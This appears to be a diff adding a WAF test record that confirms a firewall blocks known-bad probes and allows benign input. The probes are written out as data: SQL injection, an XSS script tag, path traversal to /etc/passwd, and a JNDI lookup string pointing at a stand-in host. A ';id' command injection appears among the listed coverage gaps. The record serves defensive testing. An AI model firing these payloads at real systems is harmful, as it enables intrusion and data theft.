@@ -1,0 +1,16 @@
+# WAF-130 — Negative security model: known-bad blocking, unknown allowed
+- Date/time: 2026-11-27 13:33 (+0545)
+- WAF profile mode used: MITIGATION (paranoia LOW)
+- Known-bad probes (expect block):
+  - SQLi `1' OR '1'='1` → 403
+  - XSS `<script>alert(1)</script>` → 403
+  - LFI `../../etc/passwd` → 403
+  - RCE JNDI `${jndi:ldap://lab.invalid/a}` → 403
+- Unknown/benign probes (expect allow):
+  - `zzz_qwerty123` → 200
+  - `search term with spaces 42` → 200
+  - `user.name+last_name@example.com` → 200
+  - `2026-11-27T13:00:00Z` → 200
+- Expected vs actual: negative model confirmed — known-bad blocked, unknown allowed
+- Status: P
+- Notes: Consistent with signature-based detection model; coverage gaps documented elsewhere (RFI, `;id`, XXE, NoSQL operators) bound the "known-bad" set.
